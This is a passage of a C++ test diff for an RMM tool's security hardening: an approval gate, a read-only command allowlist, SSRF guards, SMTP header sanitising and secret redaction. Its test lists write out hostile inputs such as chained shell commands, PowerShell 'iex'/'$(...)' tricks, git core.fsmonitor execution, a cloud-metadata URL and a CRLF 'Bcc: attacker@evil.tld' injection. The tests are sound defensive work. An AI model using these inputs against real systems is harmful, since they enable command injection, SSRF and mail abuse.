+    const std::string masked = mass::rmm::mask_sensitive_log_text(raw_log);
+    EXPECT_EQ(masked.find("deadbeef123456"), std::string::npos);
+    EXPECT_EQ(masked.find("eyJhbGciOi"), std::string::npos);
+    EXPECT_EQ(masked.find("SECRET_TG"), std::string::npos);
+    EXPECT_EQ(masked.find("MySuperSecret123"), std::string::npos);
+    EXPECT_NE(masked.find("***REDACTED***"), std::string::npos);
+
+    std::filesystem::remove_all(bkp_dir, ec);
+    std::filesystem::remove(db_path, ec);
+}
+
+// ==================== STAGE 9 REGRESSION, GATE & TURKISH UTF-8 TESTS ====================
+
+TEST(RmmV7Stage9RegressionTest, ActionExecutionGateNeverInvokesUncheckedOnDenyOrPendingAndHandlesTurkishUtf8) {
+    int unchecked_calls = 0;
+    std::vector<std::string> audit_events;
+    mass::rmm::ActionExecutionGate<bool> gate(
+        [&](const std::string&, const std::string&, const std::string&, const nlohmann::json&) -> bool {
+            ++unchecked_calls;
+            return true;
+        },
+        [&](const mass::rmm::ActionExecutionGate<bool>::Request&, const mass::rmm::PolicyVerdict&) -> std::string {
+            return "act_pending_s9";
+        },
+        [&](const mass::rmm::ActionExecutionGate<bool>::Request&, const mass::rmm::PolicyVerdict&,
+            const std::string& st, const std::string&) {
+            audit_events.push_back(st);
+        });
+
+    // 1. Hybrid shutdown from chat MUST queue and NEVER invoke unchecked_fn_
+    mass::rmm::ActionExecutionGate<bool>::Request req;
+    req.node_id = "PROFOS\xC3\x96R-PC"; // UTF-8 "PROFOSÖR-PC"
+    req.action = "power.control";
+    req.params = {{"mode", "shutdown"}, {"delay_sec", 0}};
+    req.actor = "admin";
+    req.actor_role = "admin";
+    req.source = "chat";
+    req.node_group_policy = "hybrid";
+    req.requested_mode = "hybrid";
+    const auto out1 = gate.execute_action(req);
+    EXPECT_EQ(out1.verdict.decision, mass::rmm::PolicyDecision::PendingApproval);
+    EXPECT_FALSE(out1.executed);
+    EXPECT_EQ(unchecked_calls, 0);
+
+    // 2. ClientPortal write attempt MUST deny and NEVER invoke unchecked_fn_
+    req.actor_role = "client_portal";
+    req.node_group_policy = "autonomous";
+    req.requested_mode = "autonomous";
+    const auto out2 = gate.execute_action(req);
+    EXPECT_EQ(out2.verdict.decision, mass::rmm::PolicyDecision::Denied);
+    EXPECT_FALSE(out2.executed);
+    EXPECT_EQ(unchecked_calls, 0);
+
+    // 3. Turkish UTF-8 characters (Ö, İ, Ş, Ü, Ç, Ğ) round-trip cleanly in RmmStore tenants
+    const auto db_path = make_temp_db("s9_turkish_utf8");
+    mass::storage::RmmStore store(db_path);
+    ASSERT_TRUE(store.init_schema());
+    const std::string tr_client = "M\xC3\xBC\xC5\x9Fteri \xC4\xB0stanbul"; // "Müşteri İstanbul"
+    const std::string tr_node = "PROFOS\xC3\x96R";                         // "PROFOSÖR"
+    const auto oid = store.create_organization("\xC3\x87" "ekirdek Org");
+    const auto cid = store.create_client(oid, tr_client, "ops@tr.local", 99.9);
+    const auto sid = store.create_site(cid, "\xC4\xB0stanbul Merkez", "TR", "Europe/Istanbul");
+    const auto gid = store.create_device_group(sid, "Geli\xC5\x9Ftirme Grubu", 1, "");
+    ASSERT_TRUE(store.assign_node_tenant(tr_node, oid, cid, sid, gid));
+    const auto nt = store.get_node_tenant(tr_node);
+    EXPECT_EQ(nt.value("client_name", ""), tr_client);
+    EXPECT_EQ(nt.value("site_name", ""), "\xC4\xB0stanbul Merkez");
+
+    std::error_code ec;
+    std::filesystem::remove(db_path, ec);
+}
+
+TEST(RmmV7ConsoleScriptAllowlistTest, OnlyStrictAllowlistedReadOnlyCommandsAutoRunInHybrid) {
+    using namespace mass::rmm;
+
+    // 1. Strict shell-free read-only allowlisted native binaries auto-run in Hybrid,
+    // still require approval in Strict, and are Denied for ReadOnly/ClientPortal.
+    // Note: git and PowerShell cmdlets/wrappers are intentionally EXCLUDED from auto-read-only
+    // to eliminate .git/config code execution and shell interpreter bypasses.
+    const std::vector<std::string> ro_cmds = {
+        "hostname",
+        "whoami",
+        "uptime",
+        "df -h",
+        "ipconfig /all",
+        "sc query Spooler",
+        "systemctl status ssh",
+        "systeminfo /fo csv",
+        "tasklist /nh",
+        "netstat -ano",
+        "route print",
+        "arp -a"
+    };
+    for (const auto& cmd : ro_cmds) {
+        const auto parsed = parse_read_only_allowlisted_command(cmd);
+        EXPECT_TRUE(parsed.allowed) << "Expected allowlisted read-only: " << cmd << " (" << parsed.reject_reason << ")";
+        EXPECT_FALSE(parsed.argv.empty());
+        EXPECT_LE(parsed.max_timeout_sec, 15);
+        EXPECT_LE(parsed.max_output_bytes, 65536u);
+
+        const auto vh = enforce_policy("node-1", "shell.exec", {{"command", cmd}, {"timeout_sec", 300}, {"max_output_bytes", 5000000}},
+            "tech1", "console", "technician", "hybrid", "hybrid");
+        EXPECT_EQ(vh.decision, PolicyDecision::Allow) << "Hybrid should auto-allow read-only: " << cmd;
+        EXPECT_EQ(vh.risk, ToolRisk::ReadOnly);
+        EXPECT_TRUE(vh.effective_params.value("read_only_shell_free", false));
+        ASSERT_TRUE(vh.effective_params.contains("direct_argv") && vh.effective_params["direct_argv"].is_array());
+        EXPECT_LE(vh.effective_params.value("timeout_sec", 999), 15);
+        EXPECT_LE(vh.effective_params.value("max_output_bytes", 9999999u), 65536u);
+
+        const auto vs = enforce_policy("node-1", "shell.exec", {{"command", cmd}},
+            "tech1", "console", "technician", "strict", "strict");
+        EXPECT_EQ(vs.decision, PolicyDecision::PendingApproval) << "Strict must still require approval: " << cmd;
+
+        const auto vr = enforce_policy("node-1", "shell.exec", {{"command", cmd}},
+            "viewer1", "console", "readonly", "hybrid", "hybrid");
+        EXPECT_EQ(vr.decision, PolicyDecision::Denied) << "ReadOnly role must be denied shell.exec";
+    }
+
+    // 2. Freeform, chained, redirected, write-flagged, multiline, or spoofed-risk script commands MUST require approval in Hybrid
+    const std::vector<nlohmann::json> blocked_cases = {
+        {{"command", "net user"}},
+        {{"command", "echo hello > out.txt"}},
+        {{"command", "whoami && hostname"}},
+        {{"command", "hostname; id"}},
+        {{"command", "Get-Process | Stop-Process"}},
+        {{"command", "ipconfig /flushdns"}},
+        {{"command", "date -s 2026-01-01"}},
+        {{"command", "route add 10.0.0.0"}},
+        {{"command", "arp -d 10.0.0.1"}},
+        {{"command", "sc stop Spooler"}},
+        {{"command", "systemctl restart nginx"}},
+        {{"command", "hostname\nwhoami"}},
+        {{"command", "whoami && net user"}, {"script_risk", "read_only"}}, // spoofed read_only tag MUST NOT bypass!
+        {{"command", "hostname"}, {"script_risk", "mutating"}},             // explicit mutating tag NEVER downgraded!
+        {{"command", "powershell -NoProfile -Command \"Get-Process | Out-File x.txt\""}, {"script_risk", "read_only"}}
+    };
+    for (const auto& prm : blocked_cases) {
+        const auto v = enforce_policy("node-1", "shell.exec", prm,
+            "tech1", "script", "technician", "hybrid", "hybrid");
+        EXPECT_EQ(v.decision, PolicyDecision::PendingApproval)
+            << "Freeform/unsafe command MUST require approval in Hybrid: " << prm.dump();
+    }
+}
+
+TEST(RmmV7ConsoleScriptAllowlistTest, HardenedAllowlistBlocksPowerShellGitRemoteHostAndCapsOutput) {
+    using namespace mass::rmm;
+
+    // 1. PowerShell parentheses (), array subexpressions @(), script blocks {}, $(), and aliases MUST be rejected
+    const std::vector<std::string> ps_bypasses = {
+        "Get-Process (Start-Process calc)",
+        "hostname @(whoami)",
+        "hostname {shutdown}",
+        "hostname $(whoami)",
+        "gps",
+        "gsv",
+        "iex",
+        "irm",
+        "iwr",
+        "Get-Process",
+        "powershell -NoProfile -Command \"Get-MpComputerStatus\"",
+        "pwsh -Command hostname"
+    };
+    for (const auto& cmd : ps_bypasses) {
+        const auto spec = parse_read_only_allowlisted_command(cmd);
+        EXPECT_FALSE(spec.allowed) << "PowerShell syntax/alias MUST be rejected: " << cmd;
+        const auto v = enforce_policy("node-1", "shell.exec", {{"command", cmd}},
+            "tech1", "console", "technician", "hybrid", "hybrid");
+        EXPECT_EQ(v.decision, PolicyDecision::PendingApproval) << "PowerShell bypass must require approval: " << cmd;
+    }
+
+    // 2. git removed from allowlist (eliminates core.fsmonitor / diff.external / textconv execution)
+    const std::vector<std::string> git_bypasses = {
+        "git status",
+        "git -c core.fsmonitor=evil.bat status",
+        "git -c diff.external=evil.exe diff",
+        "git -c diff.textconv=evil log"
+    };
+    for (const auto& cmd : git_bypasses) {
+        const auto spec = parse_read_only_allowlisted_command(cmd);
+        EXPECT_FALSE(spec.allowed) << "git MUST NOT be auto-read-only: " << cmd;
+        const auto v = enforce_policy("node-1", "shell.exec", {{"command", cmd}},
+            "tech1", "console", "technician", "hybrid", "hybrid");
+        EXPECT_EQ(v.decision, PolicyDecision::PendingApproval) << "git must require approval in Hybrid: " << cmd;
+    }
+
+    // 3. Remote host flags (/S, /U, /P, -ComputerName, -CN, --host, -H, -M, \\remote) MUST be rejected
+    const std::vector<std::string> remote_bypasses = {
+        "tasklist /S 10.0.0.5",
+        "tasklist /S 10.0.0.5 /U admin /P pass",
+        "systeminfo /S remote-pc",
+        "sc \\\\remote-pc query Spooler",
+        "systemctl -H root@10.0.0.5 status ssh",
+        "systemctl --host 10.0.0.5 status ssh",
+        "systemctl --host=10.0.0.5 status ssh",
+        "systemctl -M othercontainer status ssh",
+        "Get-Process -ComputerName remote-pc",
+        "hostname -ComputerName remote-pc",
+        "hostname --host 10.0.0.5"
+    };
+    for (const auto& cmd : remote_bypasses) {
+        const auto spec = parse_read_only_allowlisted_command(cmd);
+        EXPECT_FALSE(spec.allowed) << "Remote host flag/target MUST be rejected: " << cmd;
+        const auto v = enforce_policy("node-1", "shell.exec", {{"command", cmd}},
+            "tech1", "console", "technician", "hybrid", "hybrid");
+        EXPECT_EQ(v.decision, PolicyDecision::PendingApproval) << "Remote host command must require approval: " << cmd;
+    }
+
+    // 4. Unallowlisted flags / extra args MUST be rejected
+    const std::vector<std::string> flag_bypasses = {
+        "hostname extraarg",
+        "ipconfig /release",
+        "ipconfig /renew",
+        "df /etc/shadow",
+        "tasklist /fi imagename",
+        "sc query Spooler extra",
+        "/tmp/hostname"
+    };
+    for (const auto& cmd : flag_bypasses) {
+        EXPECT_FALSE(parse_read_only_allowlisted_command(cmd).allowed)
+            << "Unallowlisted flag/arg MUST be rejected: " << cmd;
+    }
+
+    // 5. Oversized output MUST be deterministically truncated to cap (<= 65536 bytes)
+    const std::string huge_out(128 * 1024, 'A');
+    const std::string capped = truncate_command_output(huge_out, 65536);
+    EXPECT_LE(capped.size(), 65536u);
+    EXPECT_NE(capped.find("[truncated]"), std::string::npos);
+
+    // 6. Real shell-free argv execution on local host (`hostname`) succeeds via direct CreateProcess/execvp
+    const auto exec_verdict = enforce_policy("node-1", "shell.exec", {{"command", "hostname"}},
+        "tech1", "console", "technician", "hybrid", "hybrid");
+    ASSERT_EQ(exec_verdict.decision, PolicyDecision::Allow);
+    const auto res = mass::node::dispatch_action({{"action", "shell.exec"}, {"params", exec_verdict.effective_params}});
+    EXPECT_TRUE(res.ok) << "Shell-free hostname failed: " << res.error;
+    EXPECT_TRUE(res.data.value("shell_free_argv", false));
+    EXPECT_FALSE(res.output.empty());
+}
+
+
+
+
+TEST(RmmV7PreApprovalAndDpapiTest, ScheduledJobPreApprovalRev3Enforcement) {
+    using namespace mass::rmm;
+    const auto db_path = make_temp_db("preapproval_rev3");
+    mass::storage::RmmStore store(db_path);
+    ASSERT_TRUE(store.init_schema());
+
+    const std::int64_t admin1_id = store.create_rbac_user("admin_a", "admin", "hash_a", 0);
+    const std::int64_t admin2_id = store.create_rbac_user("admin_b", "admin", "hash_b", 0);
+    const std::int64_t tech_id = store.create_rbac_user("tech_c", "technician", "hash_c", 0);
+    ASSERT_GT(admin1_id, 0);
+    ASSERT_GT(admin2_id, 0);
+    ASSERT_GT(tech_id, 0);
+
+    auto admin1 = store.get_rbac_user("admin_a");
+    auto admin2 = store.get_rbac_user("admin_b");
+    auto tech = store.get_rbac_user("tech_c");
+    ASSERT_TRUE(admin1.has_value() && admin2.has_value() && tech.has_value());
+
+    mass::storage::ScheduledJobRecord jrec;
+    jrec.name = "Nightly Patch";
+    jrec.script_id = 0;
+    jrec.action = "patch.install";
+    jrec.params = {{"auto", true}};
+    jrec.target_type = "group";
+    jrec.target_id = "1";
+    jrec.interval_minutes = 60;
+    const std::int64_t job_id = store.create_job(jrec);
+    ASSERT_GT(job_id, 0);
+
+    const std::vector<std::string> orig_nodes = {"node-1", "node-2"};
+    const std::string mh = compute_member_set_hash(orig_nodes);
+    const std::string bh = compute_job_preapproval_binding_hash(
+        job_id, "group", "1", mh, "reapprove_on_change",
+        "patch.install", {{"auto", true}}, 0, "", "mutating", 60);
+
+    const std::int64_t now_ep = 1800000000LL;
+
+    // 1. NEGATIVE: Technician cannot create pre-approval
+    EXPECT_FALSE(store.create_job_preapproval(
+        job_id, *tech, bh, mh, orig_nodes, "reapprove_on_change", "mutating", now_ep, 30, 2, false).ok);
+
+    // 2. NEGATIVE: Validity > 90 days rejected
+    EXPECT_FALSE(store.create_job_preapproval(
+        job_id, *admin1, bh, mh, orig_nodes, "reapprove_on_change", "mutating", now_ep, 91, 2, false).ok);
+
+    // 3. Default validity (0 passed -> 30 days) + max_runs=2 + strict override + tamper + drift
+    const auto cr = store.create_job_preapproval(
+        job_id, *admin1, bh, mh, orig_nodes, "reapprove_on_change", "destructive", now_ep, 0, 2, false);
+    ASSERT_TRUE(cr.ok) << cr.error;
+    EXPECT_EQ(cr.approval_state, "active");
+
+    // Verify default 30-day expiry stored
+    const auto listed = store.list_job_preapprovals(job_id);
+    ASSERT_EQ(listed.size(), 1u);
+    EXPECT_EQ(listed[0]["valid_until_epoch"].get<std::int64_t>(), now_ep + 30LL * 86400LL);
+
+    // NEGATIVE: Strict group policy overrides valid pre-approval
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "node-1", "strict", bh, mh, now_ep + 100).ok);
+
+    // NEGATIVE: Expired window rejected
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", bh, mh, now_ep + 31LL * 86400LL).ok);
+
+    // NEGATIVE: Tampered script/params (binding_hash mismatch) rejected
+    const std::string tampered_bh = compute_job_preapproval_binding_hash(
+        job_id, "group", "1", mh, "reapprove_on_change",
+        "patch.install", {{"auto", true}, {"evil", true}}, 0, "", "mutating", 60);
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", tampered_bh, mh, now_ep + 100).ok);
+
+    // POSITIVE: Run 1 & 2 succeed (destructive gets >=60s countdown); Run 3 rejected (max_runs=2)
+    const auto run1 = store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", bh, mh, now_ep + 100);
+    EXPECT_TRUE(run1.ok) << run1.error;
+    EXPECT_GE(run1.min_countdown_sec, 60);
+    EXPECT_TRUE(store.verify_and_consume_job_preapproval(job_id, "node-2", "hybrid", bh, mh, now_ep + 200).ok);
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", bh, mh, now_ep + 300).ok);
+
+    // 4. NEGATIVE: Group membership drift suspends reapprove_on_change pre-approval!
+    const auto cr_drift = store.create_job_preapproval(
+        job_id, *admin1, bh, mh, orig_nodes, "reapprove_on_change", "mutating", now_ep, 30, 5, false);
+    ASSERT_TRUE(cr_drift.ok);
+    const std::string drifted_mh = compute_member_set_hash({"node-1", "node-2", "prod-db-03"});
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "prod-db-03", "hybrid", bh, drifted_mh, now_ep + 100).ok);
+    // Even original node cannot run after drift suspended it!
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", bh, mh, now_ep + 120).ok);
+
+    // 5. Dual-control (Two-Eyes / Four-Eyes): pending until distinct Admin B signs; self-cosign rejected; disabling Admin B invalidates!
+    const auto cr_dual = store.create_job_preapproval(
+        job_id, *admin1, bh, mh, orig_nodes, "reapprove_on_change", "mutating", now_ep, 30, 5, true);
+    ASSERT_TRUE(cr_dual.ok);
+    EXPECT_EQ(cr_dual.approval_state, "pending_second_approval");
+
+    // Cannot run before Admin B co-signs
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", bh, mh, now_ep + 100).ok);
+    // Admin A cannot self-cosign!
+    EXPECT_FALSE(store.cosign_job_preapproval(cr_dual.id, *admin1, bh, mh).ok);
+    // Technician cannot co-sign!
+    EXPECT_FALSE(store.cosign_job_preapproval(cr_dual.id, *tech, bh, mh).ok);
+    // Admin B co-signs -> becomes active!
+    const auto cs = store.cosign_job_preapproval(cr_dual.id, *admin2, bh, mh);
+    ASSERT_TRUE(cs.ok) << cs.error;
+    EXPECT_EQ(cs.approval_state, "active");
+    const auto dual_run = store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", bh, mh, now_ep + 100);
+    EXPECT_TRUE(dual_run.ok) << dual_run.error;
+    EXPECT_EQ(dual_run.approver, "admin_a");
+    EXPECT_EQ(dual_run.second_approver, "admin_b");
+
+    // Disabling Admin B immediately invalidates dual-control pre-approval!
+    ASSERT_TRUE(store.update_rbac_user(admin2_id, "admin", 0, false));
+    EXPECT_FALSE(store.verify_and_consume_job_preapproval(job_id, "node-1", "hybrid", bh, mh, now_ep + 200).ok);
+
+    std::error_code ec;
+    std::filesystem::remove(db_path, ec);
+}
+
+TEST(RmmV7PreApprovalAndDpapiTest, DpapiWalCleanupRequiresReentryAndPortableBkpV1) {
+    using namespace mass::rmm;
+    const auto db_path = make_temp_db("dpapi_dr_v1");
+    mass::storage::RmmStore store(db_path);
+    ASSERT_TRUE(store.init_schema());
+
+    // 1. Insert plaintext secret, migrate -> WAL truncated & zero plaintext in DB
+    const std::int64_t ch_id = store.create_channel("OpsTelegram", "telegram", R"({"bot_token":"SUPER_SECRET_BOT_999"})", "warn");
+    ASSERT_GT(ch_id, 0);
+    EXPECT_TRUE(store.flush_wal_and_vacuum());
+
+    // 2. Unreadable DPAPI blob (simulated Machine B restore) returns requires_reentry without crash
+    const auto bad_chk = unprotect_secret_checked("dpapi_v1:bm90X2FfcmVhbF9kcGFwaV9ibG9iX2Zyb21fbWFjaGluZV9h");
+    EXPECT_FALSE(bad_chk.ok);
+    EXPECT_TRUE(bad_chk.requires_reentry);
+    EXPECT_TRUE(bad_chk.plaintext.empty());
+
+    // 3. Portable bkp_v1: rejects short passphrase, wrong passphrase, and cross-row AAD transplant!
+    const std::string pass = "Strong-DR-Recovery-Passphrase-2026!";
+    EXPECT_TRUE(export_portable_secret_bkp_v1("secret", "short_pass", "aad1").empty());
+    const std::string bkp = export_portable_secret_bkp_v1("top-secret-webhook", pass, "rmm_channels:1:config_json");
+    ASSERT_EQ(bkp.rfind("bkp_v1:", 0), 0u);
+    EXPECT_FALSE(restore_portable_secret_bkp_v1(bkp, "Wrong-Recovery-Passphrase-2026!!", "rmm_channels:1:config_json").has_value());
+    EXPECT_FALSE(restore_portable_secret_bkp_v1(bkp, pass, "rmm_channels:2:config_json").has_value()); // AAD mismatch!
+    const auto dec = restore_portable_secret_bkp_v1(bkp, pass, "rmm_channels:1:config_json");
+    ASSERT_TRUE(dec.has_value());
+    EXPECT_EQ(*dec, "top-secret-webhook");
+
+    // 4. Full RmmStore portable bundle export -> import round-trip
+    const auto bundle = store.export_portable_secrets_bundle(pass);
+    ASSERT_TRUE(bundle.value("ok", false)) << bundle.dump();
+    EXPECT_EQ(bundle["channels"].size(), 1u);
+    // Wrong passphrase import fails closed
+    const auto bad_imp = store.import_portable_secrets_bundle(bundle, "Wrong-Recovery-Passphrase-2026!!");
+    EXPECT_FALSE(bad_imp.value("ok", true));
+    // Correct passphrase restores & re-seals under local DPAPI
+    const auto ok_imp = store.import_portable_secrets_bundle(bundle, pass);
+    EXPECT_TRUE(ok_imp.value("ok", false)) << ok_imp.dump();
+    EXPECT_EQ(ok_imp.value("restored", 0), 1);
+
+    // Readability audit passes with 0 unreadable rows
+    const auto audit = store.audit_secret_readability();
+    EXPECT_TRUE(audit.value("ok", false));
+    EXPECT_EQ(audit.value("unreadable_count", -1), 0);
+
+    std::error_code ec;
+    std::filesystem::remove(db_path, ec);
+}
+
+
+TEST(RmmV7Phase4HardeningTest, NodeHttpSsrfGuardAndSensitiveEnvRedaction) {
+    // 1. NEGATIVE: network.http_check blocks AWS/GCP/Azure cloud metadata & internal hosts by default
+    const auto ssrf_meta = mass::node::dispatch_action({
+        {"action", "network.http_check"},
+        {"params", {{"url", "http://169.254.169.254/latest/meta-data"}}}
+    });
+    EXPECT_FALSE(ssrf_meta.ok);
+    EXPECT_TRUE(ssrf_meta.data.value("ssrf_blocked", false));
+
+    // Even with explicit allow_private=true, cloud metadata 169.254.169.254 MUST remain strictly blocked!
+    const auto ssrf_meta_priv = mass::node::dispatch_action({
+        {"action", "network.http_check"},
+        {"params", {{"url", "http://169.254.169.254/latest/meta-data"}, {"allow_private", true}}}
+    });
+    EXPECT_FALSE(ssrf_meta_priv.ok);
+    EXPECT_TRUE(ssrf_meta_priv.data.value("ssrf_blocked", false));
+
+    const auto ssrf_loop = mass::node::dispatch_action({
+        {"action", "network.http_check"},
+        {"params", {{"url", "http://127.0.0.1:6280/api/status"}}}
+    });
+    EXPECT_FALSE(ssrf_loop.ok);
+    EXPECT_TRUE(ssrf_loop.data.value("ssrf_blocked", false));
+
+    // 2. NEGATIVE: web.fetch and web.read_html block cloud metadata & loopback SSRF
+    const auto wf_meta = mass::node::dispatch_action({
+        {"action", "web.fetch"},
+        {"params", {{"url", "http://169.254.169.254/latest/meta-data"}}}
+    });
+    EXPECT_FALSE(wf_meta.ok);
+    EXPECT_NE(wf_meta.error.find("SSRF"), std::string::npos);
+
+    const auto wr_loop = mass::node::dispatch_action({
+        {"action", "web.read_html"},
+        {"params", {{"source", "http://127.0.0.1:6280/"}}}
+    });
+    EXPECT_FALSE(wr_loop.ok);
+    EXPECT_NE(wr_loop.error.find("SSRF"), std::string::npos);
+
+    // 3. Sensitive environment variables MUST be redacted by system.env
+#ifdef _WIN32
+    _putenv_s("MASS_TEST_OPENAI_KEY", "sk-live-secret-99999");
+    _putenv_s("MASS_TEST_WEBHOOK_URL", "https://hooks.slack.com/services/T0/B0/XYZ");
+    _putenv_s("MASS_TEST_SAFE_VAR", "visible_value_ok");
+#else
+    setenv("MASS_TEST_OPENAI_KEY", "sk-live-secret-99999", 1);
+    setenv("MASS_TEST_WEBHOOK_URL", "https://hooks.slack.com/services/T0/B0/XYZ", 1);
+    setenv("MASS_TEST_SAFE_VAR", "visible_value_ok", 1);
+#endif
+    const auto env_res = mass::node::dispatch_action({
+        {"action", "system.env"},
+        {"params", {{"filter", "MASS_TEST_"}}}
+    });
+    ASSERT_TRUE(env_res.ok);
+    EXPECT_EQ(env_res.output.find("sk-live-secret-99999"), std::string::npos);
+    EXPECT_EQ(env_res.output.find("hooks.slack.com"), std::string::npos);
+    EXPECT_NE(env_res.output.find("MASS_TEST_OPENAI_KEY=[REDACTED]"), std::string::npos);
+    EXPECT_NE(env_res.output.find("MASS_TEST_WEBHOOK_URL=[REDACTED]"), std::string::npos);
+    EXPECT_NE(env_res.output.find("MASS_TEST_SAFE_VAR=visible_value_ok"), std::string::npos);
+}
+
+TEST(RmmV7SmtpAndPatchHardeningTest, SmtpValidationSsrfHeaderSanitizeAndChannelMasking) {
+    using namespace mass::rmm;
+
+    // 1. Valid SMTP config (STARTTLS + multiple recipients)
+    const nlohmann::json valid_cfg = {
+        {"smtp_host", "smtp.gmail.com"},
+        {"smtp_port", 587},
+        {"tls_mode", "starttls"},
+        {"smtp_user", "alerts@example.com"},
+        {"smtp_pass", "app-password-secret"},
+        {"from_email", "alerts@example.com"},
+        {"to_email", "admin@example.com, noc@example.com"}
+    };
+    const auto ok_res = validate_smtp_config(valid_cfg, false);
+    ASSERT_TRUE(ok_res.ok) << ok_res.error;
+    EXPECT_EQ(ok_res.normalized.port, 587);
+    EXPECT_EQ(ok_res.normalized.tls_mode, "starttls");
+    ASSERT_EQ(ok_res.normalized.to_addrs.size(), 2u);
+
+    // 2. NEGATIVE: SSRF blocks localhost, loopback, cloud metadata, and RFC1918 unless allow_private_relay
+    for (const char* bad_host : {"localhost", "127.0.0.1", "169.254.169.254", "192.168.1.50"}) {
+        auto cfg = valid_cfg;
+        cfg["smtp_host"] = bad_host;
+        const auto bad = validate_smtp_config(cfg, false);
+        EXPECT_FALSE(bad.ok) << "Expected SSRF rejection for SMTP host: " << bad_host;
+    }
+
+    // 3. NEGATIVE: CRLF injection in subject neutralized & CRLF in email address rejected
+    const std::string cleaned = sanitize_smtp_header("Critical Alert\r\nBcc: attacker@evil.tld");
+    EXPECT_EQ(cleaned.find('\r'), std::string::npos);
+    EXPECT_EQ(cleaned.find('\n'), std::string::npos);
+    auto crlf_cfg = valid_cfg;
+    crlf_cfg["to_email"] = "admin@example.com\r\nBcc:evil@x.io";
+    EXPECT_FALSE(validate_smtp_config(crlf_cfg, false).ok);
+
+    // 4. RmmStore encrypts SMTP channel password at rest & NEVER leaks it in list_channels()
+    const auto db_path = make_temp_db("smtp_channel_secret");
+    mass::storage::RmmStore store(db_path);
+    ASSERT_TRUE(store.init_schema());
+    const auto ch_id = store.create_channel("NOC Email", "email", valid_cfg, "warn");
+    ASSERT_GT(ch_id, 0);
+    const auto listed = store.list_channels();
+    ASSERT_EQ(listed.size(), 1u);
+    EXPECT_EQ(listed[0].value("kind", ""), "email");
+    EXPECT_EQ(listed.dump().find("app-password-secret"), std::string::npos);
+    const auto for_delivery = store.list_channels_for_delivery();
+    ASSERT_EQ(for_delivery.size(), 1u);
+    EXPECT_NE(for_delivery[0].value("config_raw", "").find("app-password-secret"), std::string::npos);
+
+    // 5. patch.reboot_schedule with {cancel: true} routes to cancel mode (never schedules a reboot!)
+    const auto cancel_res = mass::node::dispatch_action({
+        {"action", "patch.reboot_schedule"},
+        {"params", {{"cancel", true}}}
+    });
+    EXPECT_EQ(cancel_res.data.value("mode", ""), "cancel");
+    EXPECT_TRUE(cancel_res.data.value("cancel", false));
+#ifdef _WIN32
+    EXPECT_TRUE(cancel_res.ok) << "Cancel with no pending shutdown should succeed cleanly: " << cancel_res.error;
+#endif
+
+    std::error_code ec;
+    std::filesystem::remove(db_path, ec);
+}
+
+
+TEST(RmmV7CloudBackupAndTicketsTest, BackupSecretsEncryptedTenantIsolatedAndTicketCommentsScoped) {
+    const auto db_path = make_temp_db("cloud_backup_tickets");
+    mass::storage::RmmStore store(db_path);
+    ASSERT_TRUE(store.init_schema());
+
+    // 1. backup.run is registered in the tool catalog as Mutating (requires Hybrid/Strict approval)
+    EXPECT_EQ(mass::rmm::get_tool_spec("backup.run").risk, mass::rmm::ToolRisk::Mutating);
+
+    // 2. Cloud Backup target encrypts keys at rest and NEVER returns secret_key in list_backup_targets()
+    const auto tid = store.upsert_backup_target(
+        0, 1, "Backblaze B2", "b2", "https://s3.us-west-004.backblazeb2.com",
+        "mast-bkp", "prod/", "us-west-004", "AKIAEXAMPLEKEY123", "SUPER_SECRET_B2_KEY_999", 30, true);
+    ASSERT_GT(tid, 0);
+    const auto listed_t = store.list_backup_targets(1);
+    ASSERT_EQ(listed_t.size(), 1u);
+    EXPECT_EQ(listed_t.dump().find("SUPER_SECRET_B2_KEY_999"), std::string::npos);
+    EXPECT_TRUE(listed_t[0].value("has_secret_key", false));
+    // Tenant 2 must NOT see Tenant 1's target
+    EXPECT_TRUE(store.list_backup_targets(2).empty());
+    // Server-internal decryption recovers secret key
+    const auto raw_t = store.get_backup_target_for_run(tid);
+    ASSERT_TRUE(raw_t.has_value());
+    EXPECT_EQ(raw_t->value("secret_key", ""), "SUPER_SECRET_B2_KEY_999");
+
+    // 3. Backup job & run history
+    const auto jid = store.upsert_backup_job(0, 1, "node-a", tid, "Nightly Docs", "[\"/etc\"]", "Daily 02:00", 14, true);
+    ASSERT_GT(jid, 0);
+    const auto rid = store.record_backup_run(jid, "node-a", tid, "snap_123", "ok", 4096, 12, "deadbeef", "OK", "");
+    ASSERT_GT(rid, 0);
+    EXPECT_EQ(store.list_backup_jobs(1).size(), 1u);
+    EXPECT_TRUE(store.list_backup_jobs(2).empty());
+    EXPECT_EQ(store.list_backup_runs(1, 10).size(), 1u);
+    EXPECT_TRUE(store.list_backup_runs(2, 10).empty());
+
+    // 4. Ticket comments: client_portal (scope=1) sees public comments only, NOT internal notes; Tenant 2 sees nothing
+    const auto tk_id = store.create_ticket(1, "node-a", "Disk warning", "SMART check", "high", "admin");
+    ASSERT_GT(tk_id, 0);
+    ASSERT_GT(store.add_ticket_comment(tk_id, "tech1", "technician", "Public update", false, 0), 0);
+    ASSERT_GT(store.add_ticket_comment(tk_id, "tech1", "technician", "Internal root-cause note", true, 0), 0);
+    EXPECT_EQ(store.list_ticket_comments(tk_id, 0).size(), 2u);
+    const auto client_cmts = store.list_ticket_comments(tk_id, 1);
+    ASSERT_EQ(client_cmts.size(), 1u);
+    EXPECT_EQ(client_cmts[0].value("body", ""), "Public update");
+    EXPECT_TRUE(store.list_ticket_comments(tk_id, 2).empty());
+    EXPECT_EQ(store.add_ticket_comment(tk_id, "evil", "client_portal", "Cross-tenant hijack", false, 2), 0);
+    EXPECT_FALSE(store.delete_ticket(tk_id, 2));
+    EXPECT_TRUE(store.delete_ticket(tk_id, 1));
+
+    // 5. Real backup.run execution on a temp file creates compressed archive + SHA-256
+    const auto tmp_dir = std::filesystem::temp_directory_path() / "mast_bkp_unit_test";
+    std::error_code ec;
+    std::filesystem::remove_all(tmp_dir, ec);
+    std::filesystem::create_directories(tmp_dir / "src", ec);
+    {
+        std::ofstream ofs(tmp_dir / "src" / "hello.txt");
